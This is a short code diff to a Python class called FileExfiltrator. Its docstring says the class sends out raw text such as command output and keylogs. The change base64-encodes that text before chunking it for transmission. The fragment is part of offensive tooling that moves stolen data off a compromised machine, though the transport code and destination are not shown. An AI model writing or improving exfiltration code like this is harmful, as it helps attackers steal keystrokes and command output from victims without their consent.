@@ -93,6 +93,8 @@ class FileExfiltrator:
         Exfiltrate raw text data
         Useful for command output, keylogs, etc.
         """
+        import base64
+
         if data_type is None:
             data_type = DATA_TYPES['COMMAND_OUTPUT']
 
@@ -101,8 +103,12 @@ class FileExfiltrator:
 
         print(f"[*] Exfiltrating text data (session: {session_id})")
 
-        # Chunk text
-        chunks = chunk_data(text)
+        # Encode text to base64 (for safe transmission)
+        text_bytes = text.encode('utf-8')
+        encoded_text = base64.b64encode(text_bytes).decode('utf-8')
+
+        # Chunk encoded text
+        chunks = chunk_data(encoded_text)
         total_chunks = len(chunks)
 
         for i, chunk in enumerate(chunks):
